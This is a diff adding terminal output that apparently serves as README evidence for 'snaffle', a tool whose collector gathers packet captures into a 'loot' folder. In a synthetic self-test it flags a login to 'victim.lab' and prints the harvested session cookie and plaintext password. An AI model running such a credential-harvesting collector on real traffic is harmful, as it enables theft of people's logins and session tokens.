@@ -1,0 +1,29 @@
+$ ./bin/snaffle collect -l 127.0.0.1:45446 -o /tmp/opencode/snaffle-readme-evidence/loot
+15:54:43.534593 [+] collector listening on 127.0.0.1:45446 (plain TCP), PCAPs -> /tmp/opencode/snaffle-readme-evidence/loot/
+
+$ ./bin/selftest -a 127.0.0.1:45446
+[+] HELLO + one HTTP FRAME accepted by 127.0.0.1:45446
+
+15:54:43.835582 [+] capture 127.0.0.1:58486 up: host=selftest iface=synthetic0 linktype=1 -> /tmp/opencode/snaffle-readme-evidence/loot/selftest-127.0.0.1_58486-20261205T155443.835508089Z.pcap
+15:54:43.835747 [credential] 10.0.0.10:44444 -> 10.0.0.20:80 | heuristic: credential-like keyword "login": POST /login HTTP/1.1
+15:54:43.835751 [HTTP] 10.0.0.10:44444 -> 10.0.0.20:80 | heuristic: credential-like data: POST /login HTTP/1.1
+15:54:43.835753 [HTTP] 10.0.0.10:44444 -> 10.0.0.20:80 | Header: Host: victim.lab
+15:54:43.835755 [session] 10.0.0.10:44444 -> 10.0.0.20:80 | heuristic: candidate session credential (replay not verified): Cookie: session=lab-session-00010203
+15:54:43.835756 [HTTP] 10.0.0.10:44444 -> 10.0.0.20:80 | Header: Cookie: session=lab-session-00010203
+15:54:43.835758 [HTTP] 10.0.0.10:44444 -> 10.0.0.20:80 | Header: Content-Type: application/x-www-form-urlencoded
+15:54:43.835760 [HTTP] 10.0.0.10:44444 -> 10.0.0.20:80 | Header: Content-Length: 27
+15:54:43.835762 [HTTP] 10.0.0.10:44444 -> 10.0.0.20:80 | heuristic: credential-like data: Body: user=admin&password=hunter2
+15:54:43.835913 [+] capture 127.0.0.1:58486 closed cleanly
+
+$ tcpdump -nn -A -r /tmp/opencode/snaffle-readme-evidence/loot/selftest-127.0.0.1_58486-20261205T155443.835508089Z.pcap 'tcp port 80'
+15:54:43.835430 IP 10.0.0.10.44444 > 10.0.0.20.80: Flags [P.], seq 1:177, ack 0, win 65535, length 176: HTTP: POST /login HTTP/1.1
+E.......@.f.
+..
+
+......P........P...v9..POST /login HTTP/1.1
+Host: victim.lab
+Cookie: session=lab-session-00010203
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 27
+
+user=admin&password=hunter2
